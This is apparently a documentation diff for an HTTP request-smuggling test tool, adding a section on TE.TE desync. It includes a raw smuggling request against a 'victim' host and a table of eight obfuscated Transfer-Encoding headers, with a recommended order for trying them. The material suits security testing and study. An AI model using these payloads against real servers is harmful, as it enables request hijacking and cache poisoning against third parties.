@@ -135,6 +135,49 @@ The builders never invent a mismatch for you — both lengths are independently
 overridable so the disagreement is always something you chose and can reason
 about.
 
+### TE.TE — duel of two Transfer-Encoding parsers
+
+Here **both** ends prefer `Transfer-Encoding` over `Content-Length`. A plain
+chunked body won't desync them — they agree. The opening is that real-world
+parsers disagree on what counts as a *valid* TE header. Send one clean
+`Transfer-Encoding: chunked` **and** one deliberately malformed TE header: the
+end that still accepts the malformed line stays in chunked mode, the end that
+rejects it falls back to the (short) `Content-Length` and reads only the
+chunk-size line — leaving the rest dangling. It is TE.CL in shape, but the
+*mechanism* is a TE-parsing discrepancy rather than a CL/TE split:
+
+```
+POST / HTTP/1.1
+Host: victim
+Content-Length: 3
+Transfer-Encoding: chunked
+Transfer-Encoding: x        <- obfuscated line (varies by --te-obfs)
+
+8
+SMUGGLED
+0
+
+```
+
+No single obfuscation works everywhere — the attacker's job is to try them one
+at a time until a front/back pair disagrees. `rawhttp` builder (`build_te_te`);
+`--te-obfs NAME` selects how the second TE header is written (enum order is the
+recommended try order):
+
+| `--te-obfs` | Obfuscated header bytes |
+|-------------|--------------------------|
+| `dupe` (default) | `Transfer-Encoding: x` (bogus value) |
+| `space-colon` | `Transfer-Encoding : chunked` (space before colon) |
+| `tab` | `Transfer-Encoding:\tchunked` (tab after colon) |
+| `leading-space` | ` Transfer-Encoding: chunked` (line folded under a space) |
+| `vert-tab` | `Transfer-Encoding:\x0bchunked` (vertical tab in value) |
+| `bad-value` | `Transfer-Encoding: chunkedX` (trailing junk) |
+| `nl` | `Transfer-Encoding:\nchunked` (bare LF in value) |
+| `cr` | `Transfer-Encoding:\rchunked` (bare CR in value) |
+
+Default `--cl1` is the same as TE.CL (just enough to consume the `{hex_len}\r\n`
+chunk-size line); override with `--cl1` for boundary testing.
+
 ---
 
 ## Confirming a desync (`--probe`)
